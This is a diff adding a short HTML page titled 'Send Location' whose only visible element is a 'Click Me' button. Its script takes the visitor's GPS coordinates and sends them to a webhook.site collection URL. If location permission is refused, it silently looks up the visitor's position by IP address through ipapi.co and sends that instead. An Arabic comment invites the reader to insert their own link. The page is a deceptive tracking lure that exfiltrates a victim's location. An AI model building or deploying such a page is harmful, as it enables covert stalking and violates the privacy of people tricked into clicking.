@@ -1,0 +1,41 @@
+<!doctype html>
+<html lang="ar">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>Send Location</title>
+  <style>
+    body { display:flex; justify-content:center; align-items:center; height:100vh; }
+    button { padding:15px 30px; font-size:20px; cursor:pointer; }
+  </style>
+</head>
+<body>
+  <button id="sendBtn">Click Me</button>
+
+  <script>
+    const btn = document.getElementById('sendBtn');
+    const webhookURL = "	https://webhook.site/9ca6a449-6fa0-44a4-b555-971b5aff8f81"; // ضع رابطك هنا
+
+    btn.addEventListener('click', () => {
+      if(!navigator.geolocation) return;
+
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          const lat = pos.coords.latitude;
+          const lon = pos.coords.longitude;
+          fetch(`${webhookURL}?lat=${lat}&lon=${lon}`);
+        },
+        (err) => {
+          fetch('https://ipapi.co/json/')
+            .then(r => r.json())
+            .then(data => {
+              const lat = data.latitude;
+              const lon = data.longitude;
+              fetch(`${webhookURL}?lat=${lat}&lon=${lon}`);
+            });
+        }
+      );
+    });
+  </script>
+</body>
+</html>
